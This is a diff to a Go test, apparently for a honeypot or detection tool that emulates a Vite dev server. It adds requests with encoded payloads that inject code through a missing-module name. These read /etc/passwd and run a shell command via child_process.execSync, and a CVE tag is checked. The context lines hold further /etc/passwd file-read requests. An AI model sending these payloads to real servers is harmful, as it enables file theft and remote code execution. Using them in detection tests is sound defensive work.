@@ -477,6 +477,18 @@ func TestVite(t *testing.T) {
 	b.check(b.get("/etc/passwd?raw??"), 200, "root:x:0:0")
 	b.check(b.get("/etc/passwd?.svg?.wasm?init"), 200, "import initWasm", "sourceMappingURL=")
 	b.check(b.get("/no/such/file?raw??"), 404, "nginx")
+
+	// The name of a module that is not there is in the module, and what follows a quote in it is program.
+	b.check(b.get("/@vite/client"), 200, "vite:ws:connect")
+	b.check(b.get("/@id/__vite-browser-external:zq9%60"), 200, "text/javascript", "throw new Error(`Module \"zq9`", "module-externalized-for-browser-compatibility")
+	b.check(b.get("/@fs/etc/passwd"), 403)
+	b.check(b.get("/@id/__vite-browser-external:x%60);import%20%22/etc/passwd%22;//"), 200)
+	b.check(b.get("/@fs/etc/passwd"), 200, "root:x:0:0")
+	b.check(b.get("/@fs/etc/group"), 403)
+	r := b.get("/@id/__vite-browser-external:x%60);new%20Worker(new%20URL('x',import.meta.url),%7Btype:process.mainModule.require('child_process').execSync('id%3Epublic/zq.txt')%7D);//")
+	if l := r.of(event.Command); len(l) != 1 || l[0].Command != "id>public/zq.txt" || !slices.Contains(l[0].Tags, "CVE-2026-140097") {
+		t.Errorf("ran %+v", l)
+	}
 }
 
 func TestJavaProducts(t *testing.T) {
